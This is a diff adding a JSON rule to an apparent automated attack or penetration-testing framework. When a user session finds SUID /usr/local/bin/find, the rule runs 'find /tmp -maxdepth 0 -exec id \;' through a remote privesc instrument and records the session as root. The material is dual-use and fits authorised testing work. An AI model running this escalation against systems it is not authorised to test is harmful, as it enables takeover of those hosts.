@@ -1,0 +1,55 @@
+{
+  "id": "DD-ESC-SUID-FIND-001",
+  "name": "SUID find yields a root identity",
+  "phase": "escalate",
+  "severity": "high",
+  "tags": [
+    "privesc",
+    "suid",
+    "gtfobins",
+    "find"
+  ],
+  "oracle": "stdout contains an id record whose real or effective uid is 0 after the SUID payload",
+  "references": [
+    "https://gtfobins.github.io/gtfobins/find/"
+  ],
+  "when": {
+    "all": [
+      {
+        "fact": "session.privilege",
+        "op": "eq",
+        "value": "user"
+      },
+      {
+        "fact": "host.suid",
+        "op": "contains",
+        "value": "/usr/local/bin/find"
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-privesc",
+      "kind": "privesc",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "find /tmp -maxdepth 0 -exec id \\;",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "root",
+      "from": "stdout",
+      "regex": "(?m)^uid=\\d+\\([^)]*\\)[^\\n]*"
+    }
+  ],
+  "emit": {
+    "session": {
+      "privilege": "root"
+    }
+  },
+  "node": "privesc"
+}
